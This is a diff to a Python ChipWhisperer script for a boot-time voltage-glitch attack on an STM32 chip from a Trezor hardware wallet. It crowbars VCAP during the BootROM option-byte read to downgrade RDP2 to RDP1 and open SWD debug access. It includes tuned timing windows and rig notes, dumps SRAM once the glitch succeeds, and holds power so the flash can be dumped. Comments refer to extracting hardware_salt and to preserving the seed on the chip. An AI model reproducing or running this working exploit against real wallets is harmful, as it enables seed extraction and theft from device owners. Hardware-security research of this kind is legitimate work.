@@ -4,39 +4,61 @@ Boot-time RDP2 -> RDP1 glitch. NEW script, based on
 scripts/1-recon_glitch_trace.py, adapted for the CURRENT storage-sim rig.
 
 WHAT IT DOES
-  Boots the chip NORMALLY into the firmware (BOOT0 low) and fires the VCAP
+  COLD power-cycles the chip with BOOT0 HIGH (the ST system/ROM bootloader, NOT
+  the Trezor firmware and NOT the Trezor flash bootloader) and fires the VCAP
   crowbar during the BootROM option-byte RDP read (reset-triggered) to corrupt
-  RDP2 -> RDP1 behaviour. glitch-1 acts in the BootROM BEFORE the firmware runs,
-  so the firmware content is irrelevant. SUCCESS = SWD enumerates (debug port
-  opens); on success it reads IDCODE / OPTCR / an SRAM word as validation.
+  RDP2 -> RDP1 behaviour. The glitch acts in the BootROM BEFORE any flash code
+  runs, so booting the system bootloader (no Trezor code) is sufficient - we do
+  NOT boot the firmware. SUCCESS = SWD enumerates (debug port opens); on success
+  it reads IDCODE / OPTCR / an SRAM word as validation.
   Read-only + crowbar: NO option-byte writes, NO erase. Safe for the chip.
 
+!!! NO FIRMWARE BOOT: default is BOOT0 HIGH = ST system bootloader. Firmware boot
+    (BOOT0 low) runs storage_init and can WIPE the seed, so it is HARD-REFUSED
+    unless G1_ALLOW_FW_BOOT=YES. We never want the firmware to boot on a
+    seed-bearing chip. (See the guard below.)
+
+!!! RIG NOTE (chip-t3, 2026-11-03): the VCAP caps were PULLED - there are NO caps
+    on VCAP (pin31/47) in this rig right now. Consequences:
+      - Crowbar pulls VCAP down HARDER and FASTER (no bulk cap to fight) -> a
+        sharper/deeper glitch dip = better injection. This is a GOOD thing.
+      - The core rail discharges almost instantly on power-off, so the long
+        power-off dwell is NOT needed for discharge (default dropped to 200ms).
+      - No SRAM remanence across the power cycle (irrelevant to glitch-1; matters
+        for a later FPB stage).
+      - The cold-boot VDD-ramp is faster with no bulk cap -> the ext window may
+        SHIFT vs any caps-on reference; re-find the range empirically.
+
 ======================= WIRING  (THIS BENCH) ==================================
-  TIO1 -> chip BOOT0.  LOW = boot the firmware (default). (For a real Trezor the
+  TIO1 -> chip BOOT0.  HIGH = ST system bootloader (DEFAULT, safe, no firmware).
+          LOW = boot the firmware = REFUSED unless G1_ALLOW_FW_BOOT=YES. (For a
+          real Trezor the
           BOOT0 pin must be lifted off its hard GND tie first; on the socket
           board it's just a socket pin.)
-  TIO4 -> chip pin 7 = NRST.  ONE wire, and it does BOTH jobs - no sense wire:
-          - DRIVES reset:  tio4='gpio_low' holds the chip in reset.
-          - TRIGGERS glitch: tio4='high_z' RELEASES reset; the line rises on the
-            chip's internal NRST pull-up and the CW trigger block senses that
-            rising edge ON THE SAME PIN (it reads the pin input the instant we
-            stop driving it). That is the whole trick - a single CW TIO can
-            drive a line low and then trigger on its own release edge.
-  TIMING: t=0 is the reset RELEASE. The glitch fires ext_offset clock cycles
-          later: ~180us @100MHz = ext ~18000. This is exactly the historical
-          "reset, then apply the glitch at ~180us" behaviour - purely a delay
-          from the reset we generate, nothing external is sensed.
+  TIO4 -> chip pin 7 = NRST.  ONE wire, both jobs (no sense wire): it drives
+          reset low AND the CW trigger block senses a RISING edge on the same
+          pin. In the DEFAULT 'power' frame the rising edge is the rail coming
+          up (see TIMING); in the 'nrst' warm frame it's the NRST release edge.
+  TIMING (default 'power' frame): t=0 is the VDD RAIL RAMP on power-up - we hold
+          NRST low while unpowered, release it, then turn power on, and the pin
+          rises as the rails come up = t=0. The glitch fires ext_offset clock
+          cycles later: ~180us @100MHz = ext ~18000. (In the 'nrst' frame t=0 is
+          instead the NRST release with power already on - a DIFFERENT instant;
+          ext windows do NOT transfer between frames.)
   CROWBAR: glitch_hp + glitch_lp FETs -> VCAP SMA (same node as glitch-2).
   CLOCK:   clkgen 100 MHz. The ext_offset window 17000-18900 (= 170-189 us after
            reset release) is DEFINED at 100 MHz. Change clkgen => rescale
            (us = ext_offset / clkgen).
-  SWD:     via ST-Link (the success check). CW handle is freed before each SWD
-           attempt (they can't both hold the USB at once).
+  SWD:     via ST-Link (the success check). CW and ST-Link are separate USB
+           devices, so the CW handle stays open throughout - swd_check never
+           touches it. Each SWD attempt resets the ST-Link (usb_reset) first.
 ================================================================================
 
 Env knobs: G1_EXT_MIN/MAX/STEP, G1_SAMPLES, G1_REPEAT, G1_WIDTH, G1_OFFSET,
 G1_CLKGEN, G1_NRST (which TIO drives+triggers reset, default tio4),
-G1_BOOT0 (low|high), G1_STOP_ON_SUCCESS, G1_COOLDOWN.
+G1_BOOT0 (low|high), G1_STOP_ON_SUCCESS, G1_COOLDOWN,
+G1_TRIGGER (default 'power' = cold power-cycle; 'por'|'nrst'),
+G1_POWER_OFF_MS (default 200 = power-off dwell for a clean POR; caps pulled).
 Run: /home/tdaly/.cwvenv/bin/python glitch1_rdp2_to_rdp1.py
 """
 import os
@@ -52,7 +74,7 @@ CLKGEN   = float(os.environ.get('G1_CLKGEN', 100e6))     # glitch-1 window @100M
 EXT_MIN  = int(os.environ.get('G1_EXT_MIN', 17000))
 EXT_MAX  = int(os.environ.get('G1_EXT_MAX', 18900))
 EXT_STEP = int(os.environ.get('G1_STEP', 1))
-SAMPLES  = int(os.environ.get('G1_SAMPLES', 8))
+SAMPLES  = int(os.environ.get('G1_SAMPLES', 3))   # 3/pt while range-finding; raise after a hit
 REPEAT   = int(os.environ.get('G1_REPEAT', 20))
 WIDTH    = int(os.environ.get('G1_WIDTH', 40))           # inert in enable_only
 OFFSET   = int(os.environ.get('G1_OFFSET', -45))
@@ -79,18 +101,30 @@ COOLDOWN = float(os.environ.get('G1_COOLDOWN', 0.1))
 # Trigger method / t=0 frame. THIS IS THE MOST IMPORTANT KNOB - the three
 # frames are DIFFERENT PHYSICAL INSTANTS and ext windows do NOT transfer
 # between them:
-#   'nrst'     - warm: NRST driven low (power on), released; t=0 = NRST rise.
-#   'poweron'  - cold: POR owns NRST; t=0 = POR-release edge (BootROM start).
-#   'old'      - cold, EXACT 1-recon/1-trezor_fun sequence (the only frame in
-#                which ext 170-189us ever worked on a genuine part, 2026-10-11):
-#                NRST driven low while UNPOWERED, released, THEN power returns;
-#                t=0 = first rising edge as rails come up (VDD-ramp edge, NOT
-#                POR-release). Differs from 'poweron' by the ramp+POR time.
-TRIGGER  = os.environ.get('G1_TRIGGER', 'nrst').lower()
-POWER_OFF_MS = float(os.environ.get('G1_POWER_OFF_MS', 60))   # power-off dwell
+#   'power' - cold power-cycle: power OFF, NRST low while UNPOWERED, released,
+#             THEN power returns; t=0 = first rising edge as the rails come up
+#             (VDD-ramp edge). The EXACT 1-recon/1-trezor_fun sequence and the
+#             ONLY frame in which ext 170-189us ever worked on a genuine part
+#             (2026-10-11). DEFAULT.
+#   'por'   - cold: chip's internal POR owns NRST (NRST floats); t=0 = POR-
+#             release edge (BootROM start). Differs from 'power' by the ramp+POR
+#             time -> ext windows do NOT transfer between them.
+#   'nrst'  - warm: power stays ON, NRST driven low then released; t=0 = NRST
+#             rise. Diagnostics only - a warm reset may not re-load the RDP latch.
+# DEFAULT = 'power' (cold power-cycle). glitch-1 is RDP2->RDP1: the RDP latch is
+# only (re)loaded from the option bytes on a TRUE POWER-ON RESET, so a warm NRST
+# (power held) never reopens the window.
+TRIGGER  = os.environ.get('G1_TRIGGER', 'power').lower()
+# Power-off dwell for a clean cold POR each shot. VCAPs are PULLED on this rig
+# (see RIG NOTE above), so the core rail drops almost instantly on power-off and
+# we do NOT need the ~1s that discharging 2.2uF would have required -> 200ms is a
+# safe cold boot and keeps the sweep ~5x faster. If the caps go back on, raise
+# this to ~1000ms (or set G1_POWER_OFF_MS).
+POWER_OFF_MS = float(os.environ.get('G1_POWER_OFF_MS', 200))  # power-off dwell (caps pulled)
 USB_RESET = '/home/tdaly/.cwvenv/usb_reset'
 
 scope = None
+HELD = False          # set True after a SUCCESS -> teardown keeps power up
 
 
 def setup_scope():
@@ -136,24 +170,25 @@ def setup_scope():
 
 def reboot_flush():
     """Reset the chip and arm the glitch on the t=0 edge.
-    nrst mode: power stays on; drive NRST low -> arm -> release. The release
-      rising edge (CW senses it on the NRST pin) is t=0.
-    poweron mode: full power-cycle; NRST left floating so the chip's internal POR
+    'power' mode (DEFAULT): the EXACT sequence of scripts/1-recon_glitch_trace.py
+      (1-trezor_fun, ext-17000-first-try 2026-10-11): full power-cycle - NRST
+      asserted low while UNPOWERED, released, THEN power returns - t=0 is the
+      first rising edge as the rails come up (VDD-ramp frame). ext 170-189us is
+      only proven HERE.
+    'por' mode: full power-cycle; NRST left floating so the chip's internal POR
       holds it low then releases on power-up - that POR-release rising edge is
       t=0 (true cold boot, same frame as mkesenheimer's VCAP-rise trigger).
-    old mode: the EXACT sequence of scripts/1-recon_glitch_trace.py
-      (1-trezor_fun, ext-17000-first-try 2026-10-11): NRST asserted low while
-      UNPOWERED, released, THEN power returns - t=0 is the first rising edge as
-      the rails come up (VDD-ramp frame). ext 170-189us is only proven HERE.
+    'nrst' mode: warm - power stays on; drive NRST low -> arm -> release. The
+      release rising edge (CW senses it on the NRST pin) is t=0.
     Either way the glitch fires ext_offset cycles after t=0."""
-    if TRIGGER == 'old':
+    if TRIGGER == 'power':
         scope.io.target_pwr = False           # power off
         setattr(scope.io, NRST, 'gpio_low')   # NRST low while unpowered
         time.sleep(POWER_OFF_MS / 1000.0)
         scope.arm()
         setattr(scope.io, NRST, 'high_z')     # release BEFORE power returns
         scope.io.target_pwr = True            # rails rise -> edge -> trigger
-    elif TRIGGER == 'poweron':
+    elif TRIGGER == 'por':
         setattr(scope.io, NRST, 'high_z')     # let the chip's POR own NRST
         scope.io.target_pwr = False           # power OFF (cold)
         time.sleep(POWER_OFF_MS / 1000.0)     # full discharge (caps off -> fast)
@@ -180,9 +215,11 @@ def trig_fired():
 
 def swd_check():
     """SWD enumerates => the boot glitch landed (RDP1 behaviour, debug open).
-    On success, IMMEDIATELY dump SRAM while power is held (G1_SRAM_DUMP=1):
-    the firmware booted BOOT0-low, so hardware_salt = SHA256(uid||otp) lives
-    in its .bss - the Replicant/chip.fail exfiltration step."""
+    On success, IMMEDIATELY dump the ENTIRE 128KB SRAM (G1_SRAM_DUMP=1) while
+    power is held. We make NO assumption about its contents: under the BOOT0-high
+    default only the ST system bootloader has run (NOT the Trezor firmware, so no
+    hardware_salt in .bss here) - we just capture all of RAM now and figure out
+    what's in it later."""
     try:
         if os.path.exists(USB_RESET):
             os.system(f'{USB_RESET} >/dev/null 2>&1')
@@ -218,28 +255,35 @@ def swd_check():
         return False, type(e).__name__
 
 
-def teardown():
+def teardown(hold=False):
+    """Disarm the crowbar FETs. If hold=False, also cut target power and release
+    the CW handle (normal end-of-run). If hold=True (after a SUCCESS), KEEP the
+    target rail powered and the CW handle live - the glitched RDP1 behaviour is
+    transient and survives ONLY while power is held, so we must not power-cycle
+    or drop the rail; we only disarm the crowbar so it stops firing."""
     global scope
     try:
         if scope:
             scope.io.glitch_lp = False
             scope.io.glitch_hp = False
-            scope.io.target_pwr = 'high_z'
-            scope.dis()
+            if not hold:
+                scope.io.target_pwr = False
+                scope.dis()
     except Exception:
         pass
 
 
 def main():
-    global scope
+    global scope, HELD
     print('=' * 68)
     print('glitch-1  RDP2 -> RDP1 boot glitch (adapted from 1-recon_glitch_trace)')
     print(f'clkgen={CLKGEN/1e6:g}MHz  NRST(drive+trigger)={NRST}  '
           f'BOOT0={"HIGH(bootloader)" if BOOT0_HI else "low(firmware)"}')
     print(f't=0 frame: {TRIGGER}'
-          + ('  (VDD-ramp edge - the ONLY frame where 170-189us is proven)'
-             if TRIGGER == 'old' else
-             '  (POR-release edge - BootROM start)' if TRIGGER == 'poweron'
+          + ('  (cold power-cycle, VDD-ramp edge - the ONLY frame where '
+             '170-189us is proven)'
+             if TRIGGER == 'power' else
+             '  (cold POR-release edge - BootROM start)' if TRIGGER == 'por'
              else '  (warm NRST release)'))
     print(f'ext {EXT_MIN}-{EXT_MAX} ({EXT_MIN/ (CLKGEN/1e6):.0f}-{EXT_MAX/(CLKGEN/1e6):.0f}us) '
           f'step {EXT_STEP}  offset {OFFSET} repeat {REPEAT} (width {WIDTH} inert)')
@@ -248,8 +292,10 @@ def main():
     scope = setup_scope()
     os.makedirs('campaigns', exist_ok=True)
     logp = os.path.join('campaigns', f'glitch1_{datetime.now():%Y%m%d_%H%M%S}.csv')
-    lw = csv.writer(open(logp, 'w', newline=''))
+    logf = open(logp, 'w', newline='')
+    lw = csv.writer(logf)
     lw.writerow(['shot', 'ext_offset', 'us_after_reset', 'result', 'info'])
+    logf.flush()
 
     shot = 0; ok_n = 0; no_trig = 0
     try:
@@ -270,6 +316,7 @@ def main():
                              'SUCCESS' if ok else 'nolink',
                              (info if ok else 'NO-FIRE' if fired is False
                               else 'trig?') if not ok else info])
+                logf.flush()                  # durable per-shot (survives a kill)
                 print(f'  [{datetime.now():%H:%M:%S}] #{shot} ext={ext} '
                       f'({us:.1f}us) -> {"SUCCESS" if ok else "nolink"}'
                       f'{trig_note}'
@@ -281,8 +328,24 @@ def main():
                     try: os.system("spd-say -r -10 'glitch one success' 2>/dev/null &")
                     except Exception: pass
                     if STOP_OK:
-                        print('[+] STOP_ON_SUCCESS - debug port open; hold this '
-                              'power state (do NOT power-cycle).')
+                        HELD = True
+                        scope.io.glitch_lp = False   # crowbar OFF, but...
+                        scope.io.glitch_hp = False
+                        scope.io.target_pwr = True    # ...HOLD the rail up
+                        print('[+] STOP_ON_SUCCESS: SWD OPEN. HOLDING STATE - chip '
+                              'powered + IDLE, crowbar disarmed, NOT power-cycled. '
+                              'The RDP1 window is transient and lives ONLY while '
+                              'this rail stays up, so this process now BLOCKS to '
+                              'keep power on. Reconnect ST-Link SWD from another '
+                              'terminal for the flash dump. Ctrl-C here to release '
+                              '(power is left UP on exit to preserve the window; '
+                              'run the disarm snippet to drop it).', flush=True)
+                        try:
+                            while True:
+                                time.sleep(3600)
+                        except KeyboardInterrupt:
+                            print('\n[+] released (power left UP to preserve state).',
+                                  flush=True)
                         return
                 # swd_check never touches the CW handle, so no reconfigure is
                 # needed between shots - just keep firing.
@@ -290,7 +353,11 @@ def main():
     finally:
         print(f'[=] done: {shot} shots, {ok_n} successes, '
               f'{no_trig} NO-FIRE (glitch never went out) -> {logp}')
-        teardown()
+        try:
+            logf.close()
+        except Exception:
+            pass
+        teardown(hold=HELD)                   # HELD after a SUCCESS -> keep power up
 
 
 if __name__ == '__main__':
